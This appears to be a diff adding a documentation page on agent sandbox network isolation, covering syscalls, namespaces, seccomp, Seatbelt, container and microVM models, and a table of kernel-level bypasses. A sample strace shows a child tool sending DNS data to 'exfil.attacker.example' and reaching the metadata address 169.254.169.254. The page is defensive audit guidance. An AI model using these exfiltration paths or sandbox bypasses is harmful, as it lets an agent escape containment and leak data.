@@ -1,0 +1,105 @@
+---
+title: Sockets and OS Isolation
+description: Layer 1 of the agentic networking stack — system calls, Linux namespaces, seccomp, Seatbelt, gVisor, and microVM boundaries.
+---
+
+import IsolationSpectrumDiagram from '../../../components/diagrams/IsolationSpectrumDiagram.astro';
+import { Aside } from '@astrojs/starlight/components';
+
+<div class="layer-meta">
+  <span>LAYER 1</span>
+  <span>KERNEL BOUNDARY</span>
+  <span>socket() · connect() · netns · seccomp · Seatbelt · vsock</span>
+</div>
+
+Every network packet an agent sends begins as an operating system call. Whether a tool is written in Go, Python, Node.js, Rust, or invoked through `bash`, it cannot send a byte over the network without asking the kernel for a socket descriptor.
+
+If you want to know whether an agent's network controls are real or advisory, start at the syscall boundary.
+
+## What happens when a tool opens a connection
+
+At the POSIX/Linux boundary, network egress and ingress reduce to a small set of syscalls:
+
+- **`socket(domain, type, protocol)`** — Allocates an endpoint. Key domains for agent security:
+  - `AF_INET` / `AF_INET6`: IPv4 and IPv6 TCP (`SOCK_STREAM`), UDP (`SOCK_DGRAM`), or raw IP (`SOCK_RAW`).
+  - `AF_UNIX`: Local filesystem or abstract-namespace sockets (Docker socket `/var/run/docker.sock`, SSH agent `$SSH_AUTH_SOCK`, systemd, local proxy bridges).
+  - `AF_PACKET`: Raw link-layer frames (requires `CAP_NET_RAW`).
+  - `AF_VSOCK`: Host-to-VM stream sockets used by Firecracker, QEMU, and Kata microVMs without exposing an IP stack.
+- **`connect()` / `sendto()` / `sendmsg()`** — Initiates outbound connections or datagrams.
+- **`bind()` / `listen()` / `accept()`** — Exposes an ingress listener (such as `opencode serve`, a local OAuth callback port, or a dev server started by the agent).
+
+Inspecting an agent's real network footprint on Linux takes one command:
+
+```bash
+strace -f -e trace=network -s 128 -- <agent-command>
+```
+
+The `-f` flag is essential. Without following forked child processes (`bash`, `curl`, `git`, `npx` MCP servers), `strace` only captures the harness process and misses Flows 3, 4, and 5a entirely.
+
+```text
+# Typical unisolated trace when a child tool ignores HTTPS_PROXY:
+[pid 4120] socket(AF_INET, SOCK_DGRAM|SOCK_CLOEXEC, IPPROTO_IP) = 3
+[pid 4120] connect(3, {sa_family=AF_INET, sin_port=htons(53), sin_addr=inet_addr("10.0.0.2")}, 16) = 0
+[pid 4120] sendto(3, "\x9a\x12\x01\x00...exfil.attacker.example...", 54, 0, NULL, 0) = 54
+[pid 4120] socket(AF_INET, SOCK_STREAM, IPPROTO_TCP) = 4
+[pid 4120] connect(4, {sa_family=AF_INET, sin_port=htons(80), sin_addr=inet_addr("169.254.169.254")}, 16) = 0
+```
+
+## Five socket isolation models
+
+Agent platforms and sandboxes sit along a spectrum from completely host-shared processes to hardware-isolated microVMs with no IP interface at all.
+
+<IsolationSpectrumDiagram />
+
+### Model 1 — Unisolated host process
+The agent and its child processes share the host's network namespace, routing table, DNS resolver, loopback interface, and `AF_UNIX` sockets. Any network restriction (such as setting `HTTP_PROXY` or checking a domain list in application code) is **advisory**: any spawned binary can open a direct socket to the internet, LAN, or `127.0.0.1`.
+
+### Model 2 — OS-level sandbox with a proxy bridge
+Popular local coding agents avoid heavy containers by using native OS primitives:
+
+- **Linux (`bubblewrap` + `CLONE_NEWNET` + `seccomp-bpf`):** Creates a new, empty network namespace containing only loopback (`lo`) and no external interfaces or routes. Because the sandbox has no IP route out, the host mounts an `AF_UNIX` socket into the sandbox and runs a bridge (`socat` or an embedded forwarder) so proxy-aware tools inside the sandbox can reach a host HTTP/SOCKS5 proxy. `seccomp-bpf` filters dangerous socket families (`AF_PACKET`, raw sockets) and blocks unprivileged namespace nesting.
+  - **Strength:** Zero container image overhead; raw TCP/UDP directly to the internet fails with `ENETUNREACH`.
+  - **Limits:** Shares the host kernel; unmodified tools that do not speak `HTTP_PROXY`/`SOCKS5` break unless a transparent TUN adapter is added; care is needed to block abstract `AF_UNIX` sockets and filesystem-mounted host sockets (`/var/run/docker.sock`, `$SSH_AUTH_SOCK`).
+- **macOS (Seatbelt / `sandbox-exec`):** macOS has no Linux-style `CLONE_NEWNET` network namespace. Local agents generate Seatbelt Policy Language (SBPL) profiles that `(deny network-outbound)` except to a specific local proxy port (`localhost:8877`, etc.).
+  - **Strength:** Native on developer MacBooks with millisecond startup.
+  - **Limits:** Shares the host loopback table (forcing careful port/PID scoping), relies on a deprecated-but-still-used Apple CLI primitive, and cannot give each sandbox an independent routing table or IP namespace.
+- **Windows (AppContainer / Restricted Tokens):** Uses Windows AppContainer capabilities (`internetClient`, `privateNetworkClientServer`) to block outbound or LAN sockets at the kernel filter layer.
+
+### Model 3 — Container with `veth` and CNI
+Standard Docker containers and Kubernetes Pods attach a virtual Ethernet pair (`veth`) between the container's network namespace and the host network namespace, assign a Pod IP, and rely on host `nftables`/`iptables`/eBPF (`NetworkPolicy`) or a sidecar proxy inside the Pod.
+
+This works well for trusted microservices, but creates four concrete problems for untrusted, high-density agents:
+1. **Untrusted packets hit the host kernel network stack:** Every malformed L2/L3/L4 frame from a compromised container traverses host kernel routing, `conntrack`, `nf_tables`, and CNI dataplanes.
+2. **Sidecars share the Pod trust boundary:** If an egress proxy runs as a sidecar inside the Pod, a kernel/container escape or misconfigured `iptables` redirect sits inside the same Pod lifecycle and consumes per-Pod memory when idle.
+3. **IP-based `NetworkPolicy` decays behind CDNs:** Agents call SaaS APIs, LLM endpoints, and package registries whose IPs rotate across CDN edges.
+4. **Pod IP exhaustion and churn:** High-density agent fleets (hundreds of mostly idle sandboxes per node) burn VPC IP allocations and trigger continuous cluster-wide `EndpointSlice` churn.
+
+### Model 4 — IP-less isolated namespace + unprivileged userspace netstack
+Instead of attaching a Pod to CNI, the sandbox receives an **isolated network namespace with no Pod IP and no direct route** (in Kubernetes, **`KEP-6313`** `spec.podNetwork: Isolated`), plus a single point-to-point `tun0` device (or for `gVisor`, a host `veth` moved into an empty isolated namespace).
+
+The packet file descriptor (`tunFD` or `AF_PACKET`) is passed over `AF_UNIX` (`SCM_RIGHTS`) to an **unprivileged userspace network stack** running on the host (UID `65534`, zero Linux capabilities, `AF_UNIX`-only `seccomp`, no Kubernetes API token, no mTLS private keys). That userspace stack terminates guest TCP/IP and Virtual DNS, then hands name-addressed streams to a separate privileged node driver that dials an external PEP over mTLS.
+
+- **Key property:** Unmodified applications inside the sandbox use ordinary sockets (`curl`, `git`, `pip`, `go get`) with zero `HTTP_PROXY` configuration, cannot bypass the boundary, never expose the host kernel TCP/IP stack to untrusted frames, and need no Pod IP or CNI plugin.
+
+### Model 5 — Hardware microVM (`KVM` / Firecracker / Kata) + `AF_VSOCK`
+When untrusted code must not share the host Linux kernel at all, agents run inside lightweight microVMs.
+
+Networking comes in two flavors:
+- **TAP / `virtio-net`:** The guest kernel runs its own TCP/IP stack over a virtual NIC connected to a host TAP device. If wired directly to a host bridge, guest packets still hit the host kernel network stack; if the TAP file descriptor is terminated by an unprivileged userspace stack on the host, the host kernel never parses guest frames.
+- **Zero-NIC `AF_VSOCK`:** The microVM boots with **no Ethernet NIC at all**. All traffic travels over a `virtio-vsock` stream channel between guest and host (for example, a guest TUN-to-`vsock` forwarder or an in-VM agent daemon), completely removing L2/L3 host interfaces.
+
+## Kernel-level bypasses to check in every audit
+
+Even when an OS sandbox or container is enabled, five low-level gaps routinely leak traffic:
+
+| Bypass Vector | Why It Happens | Required Mitigation |
+| :--- | :--- | :--- |
+| **`CAP_NET_RAW`** | Lets a process craft raw IP/ICMP packets or spoof headers via `SOCK_RAW` / `AF_PACKET`. | Explicitly `capabilities.drop: ["ALL"]` and verify `CapEff: 0` in `/proc/<pid>/status`. |
+| **Host `AF_UNIX` sockets** | Network namespaces isolate `AF_INET`/`AF_INET6`, **not** filesystem-bound Unix sockets (`/var/run/docker.sock`, `$SSH_AUTH_SOCK`, D-Bus, X11/Wayland). | Mount namespace isolation; never bind-mount host runtime sockets into the sandbox. |
+| **Abstract `AF_UNIX` sockets** | Abstract sockets (prefixed with `\0`) live in the **network namespace**. Sharing host netns exposes them even inside a mount namespace. | Always isolate `CLONE_NEWNET` (or block `AF_UNIX` via `seccomp` where unused). |
+| **IPv6 dual-stack neglect** | Firewall or proxy rules block IPv4 (`0.0.0.0/0`) while leaving IPv6 (`::/0`) or `::1` open. | Enforce deny-by-default on both `AF_INET` and `AF_INET6`, or remove the interface entirely. |
+| **Loopback inheritance on macOS / host-netns** | Blocking external IPs while leaving `127.0.0.1` open exposes local LLM servers, IDE backends, agent daemons, and local admin ports. | Isolate loopback (Linux `CLONE_NEWNET`) or strictly allowlist only the single proxy listener port. |
+
+<Aside type="note" title="Privilege separation principle">
+Borrowing from OpenSSH and Capsicum, strong agent isolation separates **untrusted packet parsing** (unprivileged process, zero capabilities, no keys) from **authenticated upstream dialing** (separate process holding mTLS identity and PEP credentials). Compromising the packet parser yields no network keys and no direct sockets.
+</Aside>
